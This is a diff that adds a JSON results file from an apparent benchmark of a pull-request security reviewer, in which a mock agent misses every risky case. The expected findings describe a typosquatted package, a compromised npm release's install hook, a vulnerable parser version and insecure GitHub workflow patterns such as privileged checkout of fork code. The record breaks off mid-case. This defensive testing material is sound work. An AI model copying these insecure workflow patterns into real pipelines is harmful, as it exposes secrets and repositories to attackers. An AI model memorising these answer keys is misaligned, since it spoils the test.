@@ -1,0 +1,1668 @@
+{
+  "metrics": {
+    "cases": 34,
+    "evaluated_cases": 34,
+    "safe_cases": 16,
+    "risky_cases": 18,
+    "errors": 0,
+    "passed": 9,
+    "semantic_passed": 9,
+    "semantic_mismatches": 0,
+    "true_positives": 0,
+    "false_positives": 17,
+    "false_negatives": 24,
+    "precision": 0.0,
+    "recall": 0.0,
+    "f1": 0.0,
+    "false_positive_rate": 0.4375,
+    "false_negative_rate": 1.0,
+    "pr_miss_rate": 1.0,
+    "safe_prs_flagged": 7,
+    "risky_prs_missed": 18,
+    "check_id_agreement": null,
+    "subject_agreement": null,
+    "severity_agreement": null,
+    "human_review_pairs": 0,
+    "human_review_agreement": null,
+    "mean_confidence_true_positives": null,
+    "mean_confidence_false_positives": 0.0
+  },
+  "cases": [
+    {
+      "name": "DEP-001-cross-env-safe",
+      "label": "safe",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [],
+      "unexpected": [
+        {
+          "agent": "dependency",
+          "check_id": "mock.manifest-changed",
+          "subject": {
+            "file_path": "package.json",
+            "key": "manifest"
+          },
+          "title": "Mock finding: dependency manifest changed",
+          "description": "This sample finding shows how Sentinel reports a dependency change.",
+          "severity": "low",
+          "recommendation": "Review the dependency changes before merging.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The submitted PR lists package.json as a changed file."
+            }
+          ],
+          "confidence": 0.0,
+          "uncertainty": [
+            "This mock review does not inspect the file contents."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_58136396e6a5c71717ce8a72b271a959ab787a49e7514ffe726cff85a700acbe"
+        }
+      ]
+    },
+    {
+      "name": "DEP-002-eslint-config-prettier-safe",
+      "label": "safe",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [],
+      "unexpected": [
+        {
+          "agent": "dependency",
+          "check_id": "mock.manifest-changed",
+          "subject": {
+            "file_path": "package.json",
+            "key": "manifest"
+          },
+          "title": "Mock finding: dependency manifest changed",
+          "description": "This sample finding shows how Sentinel reports a dependency change.",
+          "severity": "low",
+          "recommendation": "Review the dependency changes before merging.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The submitted PR lists package.json as a changed file."
+            }
+          ],
+          "confidence": 0.0,
+          "uncertainty": [
+            "This mock review does not inspect the file contents."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_58136396e6a5c71717ce8a72b271a959ab787a49e7514ffe726cff85a700acbe"
+        }
+      ]
+    },
+    {
+      "name": "DEP-003-fast-xml-parser-safe",
+      "label": "safe",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [],
+      "unexpected": [
+        {
+          "agent": "dependency",
+          "check_id": "mock.manifest-changed",
+          "subject": {
+            "file_path": "package.json",
+            "key": "manifest"
+          },
+          "title": "Mock finding: dependency manifest changed",
+          "description": "This sample finding shows how Sentinel reports a dependency change.",
+          "severity": "low",
+          "recommendation": "Review the dependency changes before merging.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The submitted PR lists package.json as a changed file."
+            }
+          ],
+          "confidence": 0.0,
+          "uncertainty": [
+            "This mock review does not inspect the file contents."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_58136396e6a5c71717ce8a72b271a959ab787a49e7514ffe726cff85a700acbe"
+        }
+      ]
+    },
+    {
+      "name": "cicd-job-permissions-read-safe",
+      "label": "safe",
+      "passed": true,
+      "semantic_passed": true,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [],
+      "unexpected": []
+    },
+    {
+      "name": "cicd-multifile-pinned-safe",
+      "label": "safe",
+      "passed": true,
+      "semantic_passed": true,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [],
+      "unexpected": []
+    },
+    {
+      "name": "cicd-pinned-actions-read-only",
+      "label": "safe",
+      "passed": true,
+      "semantic_passed": true,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [],
+      "unexpected": []
+    },
+    {
+      "name": "cicd-pull-request-target-labeler",
+      "label": "safe",
+      "passed": true,
+      "semantic_passed": true,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [],
+      "unexpected": []
+    },
+    {
+      "name": "cicd-reusable-pinned-safe",
+      "label": "safe",
+      "passed": true,
+      "semantic_passed": true,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [],
+      "unexpected": []
+    },
+    {
+      "name": "cicd-third-party-action-sha-bump",
+      "label": "safe",
+      "passed": true,
+      "semantic_passed": true,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [],
+      "unexpected": []
+    },
+    {
+      "name": "cicd-untrusted-title-via-env",
+      "label": "safe",
+      "passed": true,
+      "semantic_passed": true,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [],
+      "unexpected": []
+    },
+    {
+      "name": "dep-lockfile-range-safe",
+      "label": "safe",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [],
+      "unexpected": [
+        {
+          "agent": "dependency",
+          "check_id": "mock.manifest-changed",
+          "subject": {
+            "file_path": "package.json",
+            "key": "manifest"
+          },
+          "title": "Mock finding: dependency manifest changed",
+          "description": "This sample finding shows how Sentinel reports a dependency change.",
+          "severity": "low",
+          "recommendation": "Review the dependency changes before merging.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The submitted PR lists package.json as a changed file."
+            }
+          ],
+          "confidence": 0.0,
+          "uncertainty": [
+            "This mock review does not inspect the file contents."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_58136396e6a5c71717ce8a72b271a959ab787a49e7514ffe726cff85a700acbe"
+        }
+      ]
+    },
+    {
+      "name": "dep-lodash-patch-bump",
+      "label": "safe",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [],
+      "unexpected": [
+        {
+          "agent": "dependency",
+          "check_id": "mock.manifest-changed",
+          "subject": {
+            "file_path": "package.json",
+            "key": "manifest"
+          },
+          "title": "Mock finding: dependency manifest changed",
+          "description": "This sample finding shows how Sentinel reports a dependency change.",
+          "severity": "low",
+          "recommendation": "Review the dependency changes before merging.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The submitted PR lists package.json as a changed file."
+            }
+          ],
+          "confidence": 0.0,
+          "uncertainty": [
+            "This mock review does not inspect the file contents."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_58136396e6a5c71717ce8a72b271a959ab787a49e7514ffe726cff85a700acbe"
+        }
+      ]
+    },
+    {
+      "name": "dep-safe-local-install-script",
+      "label": "safe",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [],
+      "unexpected": [
+        {
+          "agent": "dependency",
+          "check_id": "mock.manifest-changed",
+          "subject": {
+            "file_path": "package.json",
+            "key": "manifest"
+          },
+          "title": "Mock finding: dependency manifest changed",
+          "description": "This sample finding shows how Sentinel reports a dependency change.",
+          "severity": "low",
+          "recommendation": "Review the dependency changes before merging.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The submitted PR lists package.json as a changed file."
+            }
+          ],
+          "confidence": 0.0,
+          "uncertainty": [
+            "This mock review does not inspect the file contents."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_58136396e6a5c71717ce8a72b271a959ab787a49e7514ffe726cff85a700acbe"
+        }
+      ]
+    },
+    {
+      "name": "docs-readme-typo",
+      "label": "safe",
+      "passed": true,
+      "semantic_passed": true,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [],
+      "unexpected": []
+    },
+    {
+      "name": "mixed-safe",
+      "label": "safe",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [],
+      "unexpected": [
+        {
+          "agent": "dependency",
+          "check_id": "mock.manifest-changed",
+          "subject": {
+            "file_path": "package.json",
+            "key": "manifest"
+          },
+          "title": "Mock finding: dependency manifest changed",
+          "description": "This sample finding shows how Sentinel reports a dependency change.",
+          "severity": "low",
+          "recommendation": "Review the dependency changes before merging.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The submitted PR lists package.json as a changed file."
+            }
+          ],
+          "confidence": 0.0,
+          "uncertainty": [
+            "This mock review does not inspect the file contents."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_58136396e6a5c71717ce8a72b271a959ab787a49e7514ffe726cff85a700acbe"
+        }
+      ]
+    },
+    {
+      "name": "release-dockerfile-digest-bump",
+      "label": "safe",
+      "passed": true,
+      "semantic_passed": true,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [],
+      "unexpected": []
+    },
+    {
+      "name": "DEP-001-cross-env-risky",
+      "label": "risky",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [
+        {
+          "agent": "dependency",
+          "check_id": "fixture.dependency.unintended-package-selection",
+          "subject": {
+            "file_path": "package.json",
+            "key": "devDependencies/crossenv"
+          },
+          "title": "DEP-001: Unintended package selection \u2014 crossenv instead of cross-env",
+          "description": "The PR intends to use the cross-env project but adds crossenv in package.json. The official project identifies cross-env as its npm distribution, so the selected package does not match the stated intent.",
+          "severity": "medium",
+          "recommendation": "Replace crossenv with the intended cross-env package after verifying the official distribution and selecting a suitable version.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 5,
+              "line_end": 5,
+              "observation": "The added devDependency is crossenv with range *. The PR title explicitly names cross-env. The official installation guide at https://github.com/kentcdodds/cross-env#installation identifies cross-env and links to https://www.npmjs.com/package/cross-env."
+            }
+          ],
+          "confidence": 0.95,
+          "uncertainty": [
+            "No resolved version or package payload was inspected; this finding establishes an identity mismatch, not current malicious behavior."
+          ],
+          "requires_human_review": true,
+          "id": "fnd_v1_72c1d51f490bfee0a13d70a1a00d49de46fa5a933848f84244d71041628fb19c"
+        }
+      ],
+      "unexpected": [
+        {
+          "agent": "dependency",
+          "check_id": "mock.manifest-changed",
+          "subject": {
+            "file_path": "package.json",
+            "key": "manifest"
+          },
+          "title": "Mock finding: dependency manifest changed",
+          "description": "This sample finding shows how Sentinel reports a dependency change.",
+          "severity": "low",
+          "recommendation": "Review the dependency changes before merging.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The submitted PR lists package.json as a changed file."
+            }
+          ],
+          "confidence": 0.0,
+          "uncertainty": [
+            "This mock review does not inspect the file contents."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_58136396e6a5c71717ce8a72b271a959ab787a49e7514ffe726cff85a700acbe"
+        }
+      ]
+    },
+    {
+      "name": "DEP-002-eslint-config-prettier-risky",
+      "label": "risky",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [
+        {
+          "agent": "dependency",
+          "check_id": "fixture.dependency.malicious-install-script",
+          "subject": {
+            "file_path": "package.json",
+            "key": "devDependencies/eslint-config-prettier"
+          },
+          "title": "DEP-002: Malicious installation payload in eslint-config-prettier 10.1.7",
+          "description": "The PR adds eslint-config-prettier 10.1.7. Published incident evidence documents an install hook invoking node install.js and a Windows launcher invoking the bundled node-gyp.dll through rundll32.",
+          "severity": "critical",
+          "recommendation": "Remove the compromised release and select a verified unaffected version. If it was installed, assess potential execution and credential exposure.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 5,
+              "line_end": 5,
+              "observation": "Adds eslint-config-prettier 10.1.7. The version diff and launcher are preserved at https://github.com/prettier/eslint-config-prettier/issues/339. The install hook and added DLL are also documented at https://safedep.io/blog/eslint-config-prettier-major-npm-supply-chain-hack."
+            }
+          ],
+          "confidence": 0.95,
+          "uncertainty": [
+            "Historical incident evidence is used; the package was not installed or executed during fixture creation.",
+            "The application operating system and whether installation occurred are unknown.",
+            "This isolated fixture does not resolve or assess the eslint peer dependency."
+          ],
+          "requires_human_review": true,
+          "id": "fnd_v1_474b32d0edc21e88a000332311002b65ee4810c3b0cd73263406e6123b318933"
+        }
+      ],
+      "unexpected": [
+        {
+          "agent": "dependency",
+          "check_id": "mock.manifest-changed",
+          "subject": {
+            "file_path": "package.json",
+            "key": "manifest"
+          },
+          "title": "Mock finding: dependency manifest changed",
+          "description": "This sample finding shows how Sentinel reports a dependency change.",
+          "severity": "low",
+          "recommendation": "Review the dependency changes before merging.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The submitted PR lists package.json as a changed file."
+            }
+          ],
+          "confidence": 0.0,
+          "uncertainty": [
+            "This mock review does not inspect the file contents."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_58136396e6a5c71717ce8a72b271a959ab787a49e7514ffe726cff85a700acbe"
+        }
+      ]
+    },
+    {
+      "name": "DEP-003-fast-xml-parser-risky",
+      "label": "risky",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [
+        {
+          "agent": "dependency",
+          "check_id": "fixture.dependency.vulnerable-package-version",
+          "subject": {
+            "file_path": "package-lock.json",
+            "key": "packages/node_modules/fast-xml-parser/advisories/GHSA-6w63-h3fj-q4vw"
+          },
+          "title": "DEP-003: fast-xml-parser 4.2.3 is affected by CVE-2023-34104",
+          "description": "The added dependency resolves to fast-xml-parser 4.2.3, within the affected range >=4.1.3, <4.2.4 for GHSA-6w63-h3fj-q4vw / CVE-2023-34104. Crafted XML entity names can cause denial of service during parsing.",
+          "severity": "high",
+          "recommendation": "Upgrade to a version outside the affected range; 4.2.4 fixes this advisory. Check other advisories before selecting a target version.",
+          "evidence": [
+            {
+              "file_path": "package-lock.json",
+              "line_start": 12,
+              "line_end": 12,
+              "observation": "The node_modules/fast-xml-parser entry resolves to 4.2.3. https://github.com/advisories/GHSA-6w63-h3fj-q4vw identifies npm fast-xml-parser >=4.1.3, <4.2.4 as affected, with 4.2.4 patched and High severity (CVSS 7.5)."
+            }
+          ],
+          "confidence": 0.99,
+          "uncertainty": [
+            "Whether untrusted XML reaches the parser and whether processEntities is disabled are unknown.",
+            "This is an affected-version match, not evidence of exploitation."
+          ],
+          "requires_human_review": true,
+          "id": "fnd_v1_9cbcedbdf8d1f67b873bbeead64a7e68c37b4a0bea447276c17a3e93d4955e5e"
+        }
+      ],
+      "unexpected": [
+        {
+          "agent": "dependency",
+          "check_id": "mock.manifest-changed",
+          "subject": {
+            "file_path": "package.json",
+            "key": "manifest"
+          },
+          "title": "Mock finding: dependency manifest changed",
+          "description": "This sample finding shows how Sentinel reports a dependency change.",
+          "severity": "low",
+          "recommendation": "Review the dependency changes before merging.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The submitted PR lists package.json as a changed file."
+            }
+          ],
+          "confidence": 0.0,
+          "uncertainty": [
+            "This mock review does not inspect the file contents."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_58136396e6a5c71717ce8a72b271a959ab787a49e7514ffe726cff85a700acbe"
+        }
+      ]
+    },
+    {
+      "name": "cicd-job-permissions-write-risky",
+      "label": "risky",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [
+        {
+          "agent": "cicd",
+          "check_id": "CICD-001",
+          "subject": {
+            "file_path": ".github/workflows/test.yml",
+            "key": "jobs/test/permissions"
+          },
+          "title": "Workflow grants write-all token permissions",
+          "description": "The job requests broad token writes while running tests; effective privileges depend on policy.",
+          "severity": "medium",
+          "recommendation": "Use a minimal job-level permission map.",
+          "evidence": [
+            {
+              "file_path": ".github/workflows/test.yml",
+              "line_start": 5,
+              "line_end": null,
+              "observation": "The test job requests write-all."
+            }
+          ],
+          "confidence": 0.95,
+          "uncertainty": [
+            "Synthetic regression input; runtime reachability is not established."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_3b48e827026e8b06f289194824e5c603f8cf4f676b4ed48d544a115ab1f69682"
+        }
+      ],
+      "unexpected": []
+    },
+    {
+      "name": "cicd-multifile-mutable-risky",
+      "label": "risky",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [
+        {
+          "agent": "cicd",
+          "check_id": "CICD-002",
+          "subject": {
+            "file_path": ".github/workflows/ci.yml",
+            "key": "jobs/build/steps/index/0/uses"
+          },
+          "title": "External action is not pinned to a full commit SHA",
+          "description": "The action reference can change after review.",
+          "severity": "medium",
+          "recommendation": "Pin the verified revision to its full commit SHA.",
+          "evidence": [
+            {
+              "file_path": ".github/workflows/ci.yml",
+              "line_start": 7,
+              "line_end": null,
+              "observation": "The external action uses the mutable v1 tag."
+            }
+          ],
+          "confidence": 0.95,
+          "uncertainty": [
+            "Synthetic regression input; runtime reachability is not established."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_bca52d9728391689a8ebe0317a2e65d40e2c37ce33d7ffbbf6344512b8af0d41"
+        },
+        {
+          "agent": "cicd",
+          "check_id": "CICD-002",
+          "subject": {
+            "file_path": ".github/workflows/ci.yml",
+            "key": "jobs/build/steps/index/1/uses"
+          },
+          "title": "External action is not pinned to a full commit SHA",
+          "description": "The action reference can change after review.",
+          "severity": "medium",
+          "recommendation": "Pin the verified revision to its full commit SHA.",
+          "evidence": [
+            {
+              "file_path": ".github/workflows/ci.yml",
+              "line_start": 8,
+              "line_end": null,
+              "observation": "The external action uses the mutable v1 tag."
+            }
+          ],
+          "confidence": 0.95,
+          "uncertainty": [
+            "Synthetic regression input; runtime reachability is not established."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_a5411aed8ecf02394fcf23870dcaa34172cd0d61aad9ba3cece5026f3461c12e"
+        },
+        {
+          "agent": "cicd",
+          "check_id": "CICD-002",
+          "subject": {
+            "file_path": ".github/workflows/ci.yml",
+            "key": "jobs/test/steps/index/0/uses"
+          },
+          "title": "External action is not pinned to a full commit SHA",
+          "description": "The action reference can change after review.",
+          "severity": "medium",
+          "recommendation": "Pin the verified revision to its full commit SHA.",
+          "evidence": [
+            {
+              "file_path": ".github/workflows/ci.yml",
+              "line_start": 12,
+              "line_end": null,
+              "observation": "The external action uses the mutable v1 tag."
+            }
+          ],
+          "confidence": 0.95,
+          "uncertainty": [
+            "Synthetic regression input; runtime reachability is not established."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_e25f5d20594ed818d2e115286e69764b54241804cf484b1c81ff3317e52b143c"
+        },
+        {
+          "agent": "cicd",
+          "check_id": "CICD-002",
+          "subject": {
+            "file_path": ".github/workflows/deploy.yaml",
+            "key": "jobs/build/steps/id/audit/uses"
+          },
+          "title": "External action is not pinned to a full commit SHA",
+          "description": "The action reference can change after review.",
+          "severity": "medium",
+          "recommendation": "Pin the verified revision to its full commit SHA.",
+          "evidence": [
+            {
+              "file_path": ".github/workflows/deploy.yaml",
+              "line_start": 8,
+              "line_end": null,
+              "observation": "The external action uses the mutable v1 tag."
+            }
+          ],
+          "confidence": 0.95,
+          "uncertainty": [
+            "Synthetic regression input; runtime reachability is not established."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_ad030c44ecbc5f7e823b28282c1130ddbb8634f370626e2f0e4e1c059f66f478"
+        }
+      ],
+      "unexpected": []
+    },
+    {
+      "name": "cicd-pull-request-target-head-checkout",
+      "label": "risky",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [
+        {
+          "agent": "cicd",
+          "check_id": "CICD-001",
+          "subject": {
+            "file_path": ".github/workflows/preview.yml",
+            "key": "permissions"
+          },
+          "title": "Workflow grants write-all token permissions",
+          "description": "permissions: write-all gives the GITHUB_TOKEN write access to every scope, far more than a preview build needs.",
+          "severity": "high",
+          "recommendation": "Set permissions to the minimum required, for example contents: read, and grant extra scopes per job.",
+          "evidence": [
+            {
+              "file_path": ".github/workflows/preview.yml",
+              "line_start": 7,
+              "line_end": null,
+              "observation": "Top-level permissions set to write-all."
+            }
+          ],
+          "confidence": 0.9,
+          "uncertainty": [
+            "Did not check repository-level default token permissions."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_b824ca782bd12b2590d2808cc2d12755dc3eba392651020d54188874907d60fd"
+        },
+        {
+          "agent": "cicd",
+          "check_id": "CICD-003",
+          "subject": {
+            "file_path": ".github/workflows/preview.yml",
+            "key": "jobs/preview"
+          },
+          "title": "Privileged workflow consumes untrusted head code",
+          "description": "The workflow is triggered by pull_request_target, which runs with the base repository's secrets and token, then checks out the pull request head and runs npm ci and a build script from it. A fork PR can execute arbitrary code with PREVIEW_DEPLOY_KEY and a write token.",
+          "severity": "critical",
+          "recommendation": "Use the pull_request trigger for building untrusted code, or split the job so the privileged part never checks out or runs PR code.",
+          "evidence": [
+            {
+              "file_path": ".github/workflows/preview.yml",
+              "line_start": 4,
+              "line_end": null,
+              "observation": "The workflow uses pull_request_target."
+            },
+            {
+              "file_path": ".github/workflows/preview.yml",
+              "line_start": 15,
+              "line_end": null,
+              "observation": "Checkout explicitly requests the PR head SHA."
+            },
+            {
+              "file_path": ".github/workflows/preview.yml",
+              "line_start": 16,
+              "line_end": null,
+              "observation": "npm ci and npm run execute checked-out PR code."
+            },
+            {
+              "file_path": ".github/workflows/preview.yml",
+              "line_start": 7,
+              "line_end": null,
+              "observation": "The workflow requests write-all token permissions."
+            },
+            {
+              "file_path": ".github/workflows/preview.yml",
+              "line_start": 18,
+              "line_end": null,
+              "observation": "The execution step references a secret in its environment."
+            }
+          ],
+          "confidence": 0.95,
+          "uncertainty": [
+            "Effective token privileges depend on repository settings and event restrictions."
+          ],
+          "requires_human_review": true,
+          "id": "fnd_v1_031a46aae19390e9cf38cf44c8a3ed8b428beafdbc606926ca2e1f6b0052239b"
+        }
+      ],
+      "unexpected": []
+    },
+    {
+      "name": "cicd-reusable-mutable-risky",
+      "label": "risky",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [
+        {
+          "agent": "cicd",
+          "check_id": "CICD-002",
+          "subject": {
+            "file_path": ".github/workflows/audit.yml",
+            "key": "jobs/audit/uses"
+          },
+          "title": "External action is not pinned to a full commit SHA",
+          "description": "A mutable reusable workflow receives inherited secrets.",
+          "severity": "high",
+          "recommendation": "Pin the reusable workflow to a verified full commit SHA.",
+          "evidence": [
+            {
+              "file_path": ".github/workflows/audit.yml",
+              "line_start": 4,
+              "line_end": null,
+              "observation": "The reusable workflow uses a branch ref."
+            },
+            {
+              "file_path": ".github/workflows/audit.yml",
+              "line_start": 5,
+              "line_end": null,
+              "observation": "Secrets are inherited by the reusable workflow."
+            }
+          ],
+          "confidence": 0.95,
+          "uncertainty": [
+            "Synthetic regression input; runtime reachability is not established."
+          ],
+          "requires_human_review": true,
+          "id": "fnd_v1_6ed97711136edb5e32950525d9cd5b3eb27da6c1506ef1c5a7baf2c92a2806be"
+        }
+      ],
+      "unexpected": []
+    },
+    {
+      "name": "cicd-unpinned-third-party-action",
+      "label": "risky",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [
+        {
+          "agent": "cicd",
+          "check_id": "CICD-002",
+          "subject": {
+            "file_path": ".github/workflows/deploy.yml",
+            "key": "jobs/deploy/steps/index/0/uses"
+          },
+          "title": "External action is not pinned to a full commit SHA",
+          "description": "The workflow references example-org/deploy-to-cloud@v2 by a movable tag and passes it DEPLOY_TOKEN. If the tag or action source is compromised, the changed code could access the production credential.",
+          "severity": "high",
+          "recommendation": "Verify the action source and pin it to a reviewed full-length commit SHA. Rotate the deployment token if untrusted action code may already have run.",
+          "evidence": [
+            {
+              "file_path": ".github/workflows/deploy.yml",
+              "line_start": 11,
+              "line_end": null,
+              "observation": "The external action is referenced by mutable tag v2."
+            },
+            {
+              "file_path": ".github/workflows/deploy.yml",
+              "line_start": 13,
+              "line_end": null,
+              "observation": "The action receives the DEPLOY_TOKEN secret."
+            }
+          ],
+          "confidence": 0.95,
+          "uncertainty": [],
+          "requires_human_review": true,
+          "id": "fnd_v1_d0b6dea34081a1034683bee1d4bed8bc16cc629c72db8bbb7c9730358f585d04"
+        }
+      ],
+      "unexpected": []
+    },
+    {
+      "name": "cicd-untrusted-title-in-script",
+      "label": "risky",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [
+        {
+          "agent": "cicd",
+          "check_id": "CICD-003",
+          "subject": {
+            "file_path": ".github/workflows/comment.yml",
+            "key": "jobs/comment/steps/index/0/run"
+          },
+          "title": "Untrusted context is interpolated into a script",
+          "description": "A PR author controls the title, which is expanded into shell script source before execution.",
+          "severity": "high",
+          "recommendation": "Pass the title through an environment variable and quote its expansion.",
+          "evidence": [
+            {
+              "file_path": ".github/workflows/comment.yml",
+              "line_start": 7,
+              "line_end": null,
+              "observation": "The run block interpolates an attacker-controlled title."
+            },
+            {
+              "file_path": ".github/workflows/comment.yml",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The workflow uses pull_request_target."
+            }
+          ],
+          "confidence": 0.9,
+          "uncertainty": [
+            "Shell semantics and escaping require review."
+          ],
+          "requires_human_review": true,
+          "id": "fnd_v1_1708c0018677b2f185761e0b4985e17737ddd0028180e7adf991dcc232cddc5d"
+        }
+      ],
+      "unexpected": []
+    },
+    {
+      "name": "cicd-write-all-permissions",
+      "label": "risky",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [
+        {
+          "agent": "cicd",
+          "check_id": "CICD-001",
+          "subject": {
+            "file_path": ".github/workflows/test.yml",
+            "key": "permissions"
+          },
+          "title": "Workflow grants write-all token permissions",
+          "description": "The workflow grants GITHUB_TOKEN write access to every permission scope even though the job only runs tests. If a workflow step or action is compromised, the token can modify repository resources.",
+          "severity": "medium",
+          "recommendation": "Declare only the permissions required by the workflow, such as contents: read, and grant additional scopes only to jobs that need them.",
+          "evidence": [
+            {
+              "file_path": ".github/workflows/test.yml",
+              "line_start": 4,
+              "line_end": null,
+              "observation": "The workflow sets permissions to write-all."
+            }
+          ],
+          "confidence": 0.95,
+          "uncertainty": [
+            "Repository or organization policy may further restrict the effective token permissions.",
+            "For pull requests from forks, GitHub issues a read-only GITHUB_TOKEN regardless of the requested permissions; the write scope applies to same-repository branches."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_58f24ce5d4d2686ed473956853875a71714d063b25f589d00be7987bcc1f4df2"
+        }
+      ],
+      "unexpected": []
+    },
+    {
+      "name": "dep-lockfile-range-risky",
+      "label": "risky",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [
+        {
+          "agent": "dependency",
+          "check_id": "DEP-003",
+          "subject": {
+            "file_path": "package-lock.json",
+            "key": "packages/node_modules/fast-xml-parser/advisories/GHSA-6w63-h3fj-q4vw"
+          },
+          "title": "DEP-003: fast-xml-parser 4.2.3 is affected by CVE-2023-34104",
+          "description": "The resolved version matches the affected range in the frozen GHSA-6w63-h3fj-q4vw research excerpt; the manifest range alone is insufficient.",
+          "severity": "high",
+          "recommendation": "Resolve to a version outside this advisory range, and check other advisories separately.",
+          "evidence": [
+            {
+              "file_path": "package-lock.json",
+              "line_start": 7,
+              "line_end": null,
+              "observation": "The lockfile resolves fast-xml-parser to 4.2.3, within >=4.1.3, <4.2.4."
+            }
+          ],
+          "confidence": 0.95,
+          "uncertainty": [
+            "Synthetic regression input; runtime reachability is not established."
+          ],
+          "requires_human_review": true,
+          "id": "fnd_v1_8b6eecc9f5e84d2a2e6b4b25a0608171b061766d95894c7729105b06d8db4a3b"
+        }
+      ],
+      "unexpected": [
+        {
+          "agent": "dependency",
+          "check_id": "mock.manifest-changed",
+          "subject": {
+            "file_path": "package.json",
+            "key": "manifest"
+          },
+          "title": "Mock finding: dependency manifest changed",
+          "description": "This sample finding shows how Sentinel reports a dependency change.",
+          "severity": "low",
+          "recommendation": "Review the dependency changes before merging.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The submitted PR lists package.json as a changed file."
+            }
+          ],
+          "confidence": 0.0,
+          "uncertainty": [
+            "This mock review does not inspect the file contents."
+          ],
+          "requires_human_review": false,
